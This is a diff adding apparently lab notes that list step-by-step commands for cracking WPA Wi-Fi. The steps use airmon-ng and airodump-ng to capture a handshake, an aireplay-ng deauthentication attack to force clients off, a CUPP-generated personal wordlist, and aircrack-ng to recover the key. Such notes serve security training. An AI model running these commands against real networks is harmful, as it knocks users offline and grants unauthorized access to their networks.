@@ -1,0 +1,34 @@
+9_aircrack_ng
+
+1. sudo airmon-ng
+2. sudo airmon-ng check
+3. sudo airmon-ng check kill
+4. sudo airmon-ng start wlan0
+5. iwconfig
+6. sudo airodump-ng wlan0mon
+7. Note the BSSID, channel, ESSID, and encryption.
+8. Stop with Ctrl+C.
+9. sudo airodump-ng -c <channel> --bssid <BSSID> -w capture wlan0mon
+10. Wait for WPA handshake: <BSSID>.
+11. If needed: sudo aireplay-ng --deauth 10 -a <BSSID> -c <client-MAC> wlan0mon
+12. Stop airodump-ng with Ctrl+C.
+13. aircrack-ng capture-01.cap
+
+CUPP
+1. cd ~/Desktop
+2. git clone https://github.com/Mebus/cupp.git
+3. cd cupp
+4. python3 cupp.py -i
+5. Answer the questions with lab information.
+6. Note the generated file, for example Albert.txt.
+7. wc -l Albert.txt
+
+Crack
+1. aircrack-ng -a2 -b <BSSID> -w ~/Desktop/cupp/Albert.txt ~/Desktop/capture-01.cap
+2. Note KEY FOUND or the not-found message.
+
+Manual's older CUPP
+1. git clone https://github.com/chetan31295/cupp.git
+2. cd cupp
+3. ./cuppy.py
+4. ./cuppy.py -i
